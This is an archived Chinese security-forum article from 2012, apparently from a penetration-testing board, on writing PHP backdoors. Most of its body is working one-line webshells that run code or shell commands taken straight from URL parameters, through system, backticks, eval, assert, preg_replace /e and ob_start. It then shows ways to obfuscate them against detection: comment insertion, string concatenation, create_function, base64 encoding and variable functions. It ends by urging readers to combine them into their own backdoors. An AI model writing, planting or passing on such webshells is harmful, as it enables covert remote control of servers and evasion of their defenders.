@@ -1,0 +1,246 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>关于php后门的编写</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>关于php后门的编写</h1>
+
+<div class="meta">
+
+作者：qingsh4n
+
+<br>
+
+发布时间：2012-08-04 22:07:45
+
+<br>
+
+浏览：16605
+
+&nbsp;&nbsp;
+
+评论：46
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">关于php后门的编写</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-08-04 22:07:45</span>
+<span class="meta_comments"><a href="articles-20615.html#comments">46</a></span>
+                        <span class="meta_author"><a href="members-profile-5886.html" title="qingsh4n" rel="author" class="article-meta-data"><i class="fa fa-user"></i>qingsh4n</a></span>
+                        <span class="meta_eyes">16605</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">0x1 原理<br>
+1、执行系统命令的函数<br>
+proc_open, popen, exec, shell_exec, passthru,system<br>
+这里只给出两个例子，其他的可以查看php手册编写<br>
+<br>
+system()<div id="code0"><pre><code class="php">---------------------------<br>
+&lt;?php<br>
+system($_GET['input']);<br>
+?&gt;<br>
+---------------------------</code></pre></div>http://192.168.247.133:81/shell.php?input=dir<br>
+<br>
+ “``”执行命令<br>
+``执行命令等价于shell_exec()函数来执行命令。<div id="code1"><pre><code class="php">------------------------------<br>
+&lt;?php<br>
+echo `$_GET[input]`;<br>
+?&gt;<br>
+-------------------------------</code></pre></div>http://192.168.247.133:81/shell.php?input=dir<br>
+再来个更短的<div id="code2"><pre><code class="php">--------------------<br>
+&lt;?=@`$_GET[c]`?&gt;<br>
+-----------------------</code></pre></div>http://192.168.247.133:81/shell.php?c=dir<br>
+注：这个要开启short_open_tag的，不过默认为on<br>
+<br>
+2、&nbsp; &nbsp; &nbsp; &nbsp; 可以执行代码的函数<br>
+eval() 函数把字符串按照 PHP 代码来计算，该字符串必须是合法的 PHP 代码，且必须以分号结尾。<div id="code3"><pre><code class="php">----------------------------<br>
+&lt;?php<br>
+eval($_GET['input']);<br>
+?&gt;<br>
+----------------------------</code></pre></div>http://192.168.247.133:81/shell.php?input=phpinfo();<br>
+<br>
+正则表达式<br>
+Preg_replace函数的作用是用来执行常规表达式的查找和替换的， Mixed preg_replace(mixed pattern, mixed replacement, mixed subject, int limit, int &amp;count)其中，Pattern是用来查找的常规表达式，replacement是用来替换的字符串，submit是要查找替换的字符串，limit是可以替换的字符串数，count是成功替换的数目。函数将返回替换后的字符串，当Pattern参数使用/e修正符时，preg_replace函数会将replacement参数当作 PHP代码执行。<div id="code4"><pre><code class="php">----------------------<br>
+&lt;?php<br>
+preg_replace("//e",$_GET[‘input’],"qingsh4n");<br>
+?&gt;<br>
+----------------------</code></pre></div>http://192.168.247.133:81/shell.php?input=phpinfo();<br>
+<br>
+assert()<br>
+assert这个函数在php语言中是用来判断一个表达式是否成立。但是其字符串参数会被执行。<div id="code5"><pre><code class="php">-----------------<br>
+&lt;?php<br>
+assert($_GET['input']);<br>
+?&gt;<br>
+-----------------</code></pre></div>http://192.168.247.133:81/shell.php?input=phpinfo();<br>
+<br>
+ob_start()<div id="code6"><pre><code class="php">--------------------<br>
+&lt;?php<br>
+$foobar = $_GET['input1'];<br>
+ob_start($foobar);<br>
+echo $_GET['input2'];<br>
+ob_end_flush();<br>
+?&gt;<br>
+---------------------</code></pre></div>http://192.168.247.133:81/shell.php?input1=system&amp;input2=dir<br>
+<br>
+更多的函数需要同志们去挖掘。<br>
+<br>
+0x2 如何混淆<br>
+1、注释/**/<div id="code7"><pre><code class="php">---------------------<br>
+&lt;?php<br>
+assert/**/($/**/{"_GET"}['input']);<br>
+?&gt;<br>
+----------------------</code></pre></div>http://192.168.247.133:81/shell.php?input=phpinfo();<br>
+<br>
+2、连接号<br>
+php中“.”为字符串连接符号<div id="code8"><pre><code class="php">--------------------<br>
+&lt;?php<br>
+$var = "a";<br>
+$var .= "ss";<br>
+$var .= "er";<br>
+$var .= "t";<br>
+$var($_GET['input']);<br>
+?&gt;<br>
+---------------------</code></pre></div>http://192.168.247.133:81/shell.php?input=phpinfo();<br>
+注：测试时发现，echo()、eval()等函数无效。<br>
+<br>
+3、创建函数<br>
+create_function() 创建一个匿名函数<div id="code9"><pre><code class="php">------------------------------<br>
+&lt;?php<br>
+$foobar = $_GET['input'];<br>
+$dyn_func = create_function('$qingsh4n', "echo $foobar;");<br>
+$dyn_func('');<br>
+?&gt;<br>
+-----------------------------------</code></pre></div>http://192.168.247.133:81/shell.php?input=phpinfo();<br>
+<br>
+5、编码函数，base64等<div id="code10"><pre><code class="php">--------------------<br>
+&lt;?php<br>
+assert(base64_decode('ZXZhbCgkX0dFVFsnaW5wdXQnXSk7'));<br>
+?&gt;<br>
+---------------------</code></pre></div>http://192.168.247.133:81/shell.php?input=phpinfo();<br>
+注：其他的编码函数有gzinflate()、gzuncompress()、gzdecode()、str_rot13()等，可以查看php手册编写。<br>
+<br>
+6、可变函数<br>
+PHP 支持可变函数的概念。这意味着如果一个变量名后有圆括号，PHP 将寻找与变量的值同名的函数，并且尝试执行它。<div id="code11"><pre><code class="php">---------------------<br>
+&lt;?php<br>
+$dyn_func = $_GET['dyn_func'];<br>
+$argument = $_GET['argument'];<br>
+$dyn_func($argument);<br>
+?&gt;<br>
+---------------------</code></pre></div>如果register_globals=on时，代码可以改为如下形式：<div id="code12"><pre><code class="php">-------------------------------<br>
+&lt;?php<br>
+$input1($input2);<br>
+?&gt;<br>
+--------------------</code></pre></div>http://192.168.247.133:81/shell.php?input1=system&amp;input2=dir<br>
+注：同样可以利用call_user_func()、array_walk()等函数<br>
+<br>
+0x3 编写自己的 webshell<br>
+通过上面的知识，可以任意组合上面写到的代码执行和混淆技术，编写属于自己的php后门应该是顺手拈来的事，如果谁有好的发现或者是奇淫技巧记得告诉我。最后附上酷壳上面关于hello world的6种变态写法，也许在这里面会找到些许灵感。如果大家有什么补充欢迎回帖。关于技术，欢迎拍砖。<br>
+<br>
+0x4 参考<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.php.net%2F" target="_blank">http://www.php.net/</a> <br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.php-security.org%2F2010%2F05%2F20%2Fmops-submission-07-our-dynamic-php%2Findex.html%23sec22" target="_blank">http://www.php-security.org/2010/05/20/mops-submission-07-our-dynamic-php/index.html#sec22</a><br>
+<a href="https://www.t00ls.com/viewthread.php?tid=18951" target="_blank">https://www.t00ls.com/viewthread.php?tid=18951</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhi.baidu.com%2Fmonyer%2Fitem%2Fa218dbadf2afc7a828ce9d63" target="_blank">http://hi.baidu.com/monyer/item/a218dbadf2afc7a828ce9d63</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fh.ackack.net%2Ftiny-php-shell.html" target="_blank">http://h.ackack.net/tiny-php-shell.html</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.rising.com.cn%2Fnewsletter%2Fnews%2F2012-06-27%2F11810.html" target="_blank">http://www.rising.com.cn/newsletter/news/2012-06-27/11810.html</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5886.html"><span>qingsh4n</span></a><span class="posts">2篇文章</span><span class="posts">18篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
